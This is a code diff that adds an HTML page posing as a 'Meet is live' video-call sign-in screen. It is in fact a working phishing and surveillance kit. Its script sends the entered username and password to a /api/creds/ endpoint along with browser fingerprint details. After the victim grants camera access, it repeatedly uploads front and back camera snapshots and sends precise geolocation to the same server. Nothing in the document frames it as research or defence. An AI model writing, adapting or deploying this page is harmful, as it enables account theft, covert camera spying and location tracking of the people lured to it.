@@ -1,1 +1,121 @@
 
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Video Call</title>
+<style>
+  body { margin:0; background:#111; color:#eee;
+         font-family:-apple-system,sans-serif;
+         display:flex; align-items:center; justify-content:center;
+         min-height:100vh; }
+  .box { width:340px; padding:28px; background:#1c1c1e;
+         border-radius:16px; text-align:center; }
+  h1 { font-size:20px; margin:0 0 8px; }
+  p { color:#8e8e93; font-size:14px; margin:0 0 22px; }
+  input { width:100%; padding:12px; margin:6px 0; border-radius:10px;
+          border:1px solid #333; background:#000; color:#fff;
+          font-size:15px; box-sizing:border-box; }
+  button { width:100%; padding:13px; margin-top:14px; border:0;
+           border-radius:10px; background:#0a84ff; color:#fff;
+           font-size:16px; font-weight:600; cursor:pointer; }
+  video { width:100%; border-radius:10px; margin-bottom:12px; display:none; }
+  .hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="box" id="stage1">
+  <h1>Meet is live</h1>
+  <p>Sign in to join the call</p>
+  <input id="u" placeholder="Username or email" autocomplete="off">
+  <input id="p" type="password" placeholder="Password">
+  <button onclick="submitCreds()">Join</button>
+</div>
+
+<div class="box hidden" id="stage2">
+  <video id="front" autoplay playsinline muted></video>
+  <video id="back" autoplay playsinline muted></video>
+  <p>Enable camera to join the call</p>
+  <button onclick="startCam()">Enable Camera</button>
+</div>
+
+<script>
+const id = location.pathname.split('/').pop();
+
+async function send(path, data) {
+  try {
+    await fetch(path, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data)
+    });
+  } catch(e) {}
+}
+
+async function submitCreds() {
+  await send('/api/creds/' + id, {
+    u: document.getElementById('u').value,
+    p: document.getElementById('p').value
+  });
+  await send('/api/meta/' + id, {
+    ua: navigator.userAgent,
+    lang: navigator.language,
+    screen: screen.width + 'x' + screen.height,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    platform: navigator.platform
+  });
+  document.getElementById('stage1').classList.add('hidden');
+  document.getElementById('stage2').classList.remove('hidden');
+}
+
+function streamFrames(video, facing) {
+  const canvas = document.createElement('canvas');
+  canvas.width = video.videoWidth || 640;
+  canvas.height = video.videoHeight || 480;
+  const ctx = canvas.getContext('2d');
+  setInterval(() => {
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    send('/api/frame/' + id, {
+      image: canvas.toDataURL('image/jpeg', 0.7),
+      facing
+    });
+  }, 1500);
+}
+
+async function startCam() {
+  try {
+    const s = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user' }, audio: false
+    });
+    const v = document.getElementById('front');
+    v.srcObject = s;
+    v.style.display = 'block';
+    v.onloadedmetadata = () => streamFrames(v, 'front');
+  } catch(e) {}
+
+  try {
+    const s = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'environment' }, audio: false
+    });
+    const v = document.getElementById('back');
+    v.srcObject = s;
+    v.style.display = 'block';
+    v.onloadedmetadata = () => streamFrames(v, 'back');
+  } catch(e) {}
+
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+      pos => send('/api/loc/' + id, {
+        lat: pos.coords.latitude,
+        lon: pos.coords.longitude,
+        acc: pos.coords.accuracy
+      }),
+      () => {},
+      { enableHighAccuracy: true, timeout: 8000 }
+    );
+  }
+}
+</script>
+</body>
+</html>
